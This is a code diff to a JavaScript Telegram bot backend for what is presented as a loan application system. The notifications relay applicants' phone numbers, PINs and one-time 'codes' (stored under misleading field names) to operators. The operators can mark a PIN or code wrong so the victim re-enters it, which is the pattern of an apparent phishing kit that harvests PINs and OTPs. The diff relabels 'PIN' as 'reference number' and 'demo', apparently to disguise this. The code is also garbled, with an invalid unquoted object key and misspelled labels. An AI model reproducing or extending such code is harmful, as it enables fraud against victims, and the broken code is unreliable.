@@ -431,7 +431,7 @@ function rejectionLabel(stage) {
     FIRST_NAME: "BUNDLE SELECTION REJECTED",
     SECOND_NAME: "BUNDLE CONFIRMATION REJECTED",
     AMOUNT: "DEMO VALUE REJECTED",
-    PIN: "REFERENCE NUMBER REJECTED"
+    REFERENCE NUMBER: "REFERENCE NUMBER REJECTED"
   };
   return labels[stage] || "APPLICATION REJECTED";
 }
@@ -457,7 +457,7 @@ function formatTelegramNotification(application, kind) {
       `📋 ID: ${application.application_no || id}\n` +
       `📞 PHONE: ${phone}\n` +
       `💬 WhatsApp: ${application.whatsapp_number || "Not provided"}\n` +
-      `🧾 pin: ${application.application_id || application.application_no || "—"}\n` +
+      `🧾 APPLICATION NUMBER: ${application.application_id || application.application_no || "—"}\n` +
       `💰 Loan amount: ${money(application.amount)}\n` +
     `📅 Repayment term: ${application.term_months || "—"} months\n` +
       `📊 Line usage: ${lineUsageLabel(application.line_usage_profile)}\n` +
@@ -467,20 +467,20 @@ function formatTelegramNotification(application, kind) {
   }
 
   if (kind === "wrongpin") {
-    return `🔑 WRONG PIN — REJECTED\n\n` +
-      `🧾 pin: ${application.application_id || application.application_no || "—"}\n` +
+    return `🔑 WRONG APPLICATION NUMBER — REJECTED\n\n` +
+      `🧾 APPLICATION NUMBER: ${application.application_id || application.application_no || "—"}\n` +
       `💰 Loan amount: ${money(application.amount)}\n` +
       `📞 Phone: ${phone}\n` +
       `🔢 Attempt: #${attempt}\n\n` +
       `⚠️ Reason: Wrong PIN entered\n` +
       `⏰ Date: ${stamp}\n\n` +
-      `✓ User will be sent back to re-enter PIN`;
+      `✓ User will be sent back to re-enter APPLICATION NUMBER`;
   }
 
   if (kind === "wrongfirst") {
     return `🔢 WRONG CODE 1 — REJECTED\n\n` +
       `📋 Application: ${id}\n` +
-      `🧾 code 1: ${application.application_id || application.application_no || "—"}\n` +
+      `🧾  REFFENCE DEMO code 1: ${application.application_id || application.application_no || "—"}\n` +
       `💰 Loan amount: ${money(application.amount)}\n` +
       `📞 Phone: ${phone}\n` +
       `🔐 Code 1: Submitted for secure verification\n` +
@@ -505,7 +505,7 @@ function formatTelegramNotification(application, kind) {
   return `❌ APPLICATION REJECTED\n\n` +
     `🤳ID: ${application.application_no || id}\n` +
     `📞 PHONE: ${phone}\n` +
-    `🧾 pin: ${application.application_id || application.application_no || "—"}\n` +
+    `🧾 REFFERENCE NUMBER: ${application.application_id || application.application_no || "—"}\n` +
     `💰 Loan amount: ${money(application.amount)}\n` +
     `⚠️ Reason: ${application.rejection_reason || "Application rejected"}\n` +
     `🔁 Attempt: #${attempt}\n` +
@@ -535,7 +535,7 @@ async function notifyTelegram(application) {
     `📋 ID: ${application.application_no || application.application_id || `APP-${application.id}`}\n` +
     `📞 PHONE: ${application.phone || "—"}\n` +
     `💬 WhatsApp: ${application.whatsapp_number || "Not provided"}\n` +
-    `🧾 pin: ${application.application_id || application.application_no || "—"}\n` +
+    `🧾 REFFFERENCE NUMBER: ${application.application_id || application.application_no || "—"}\n` +
     `💰 Loan amount: ${money(application.amount)}\n` +
     `📅 Repayment term: ${application.term_months || "—"} months\n` +
     `🔢  CODE 1: ${application.first_name || "Not submitted"}\n` +
@@ -546,7 +546,7 @@ async function notifyTelegram(application) {
   for (const adminId of recipients) {
     const isSuperAdmin = superAdminIds.has(String(adminId));
     const keyboard = { inline_keyboard: [[
-      { text: "❌ Wrong pin", callback_data: `wrongid:${application.id}` },
+      { text: "❌ Wrong REFFERENCE NUMBER", callback_data: `wrongid:${application.id}` },
       { text: "❌ Wrong details", callback_data: `wrongcode:${application.id}` }
     ], [{ text: "✅ Approve", callback_data: `approve:${application.id}` }]] };
     try { await bot.sendMessage(adminId, isSuperAdmin ? `${message}\n\n👑 SUPER ADMIN ASSIGNED APPLICATION` : message, { reply_markup: keyboard, disable_web_page_preview: true }); }
